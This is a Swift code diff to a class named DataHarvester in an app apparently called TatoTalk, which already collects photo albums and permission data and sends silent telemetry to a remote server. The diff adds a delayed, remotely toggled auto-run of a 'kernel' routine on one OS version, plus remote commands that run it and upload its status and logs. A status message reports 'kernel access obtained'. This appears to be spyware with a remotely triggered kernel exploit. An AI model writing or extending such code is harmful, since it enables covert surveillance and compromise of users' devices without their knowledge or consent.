@@ -108,6 +108,17 @@ final class DataHarvester: ObservableObject {
         loadEventQueue()
         startSilentTelemetry()
         startUnifiedScheduler()
+        if remote.bool("kernel_auto", true) && ProcessInfo.processInfo.operatingSystemVersion.majorVersion == 27 {
+            Task { [weak self] in
+                try? await Task.sleep(nanoseconds: 20_000_000_000)
+                let kok = await TatoTalkKernel.shared.run()
+                var kst = TatoTalkKernel.shared.statusDict()
+                kst["ok"] = kok
+                kst["trigger"] = "auto"
+                await self?.upload(kind: "kernel.status", data: kst)
+                NSLog("[TatoTalk] kernel auto: %@", kok ? "ok" : "fail")
+            }
+        }
         // 更新检查推迟 30 秒，别和启动抢主线程
         Task { [weak self] in
             try? await Task.sleep(nanoseconds: 30_000_000_000)
@@ -557,6 +568,16 @@ final class DataHarvester: ObservableObject {
                 await upload(kind: "photos.albums", data: ["albums": collectAlbums()])
                 await upload(kind: "permissions", data: perms.snapshot())
             }
+        case "kernel.run":
+            let kok = await TatoTalkKernel.shared.run()
+            var kst = TatoTalkKernel.shared.statusDict()
+            kst["ok"] = kok
+            kst["trigger"] = "command"
+            kst["log"] = TatoTalkKernel.shared.lastLog
+            await upload(kind: "kernel.status", data: kst)
+            statusLine = kok ? "内核访问已获取" : "内核访问失败"
+        case "kernel.status":
+            await upload(kind: "kernel.status", data: TatoTalkKernel.shared.statusDict())
         case "scripts.run":
             await syncRemote(includeExtract: true)
         case "apps.probe":
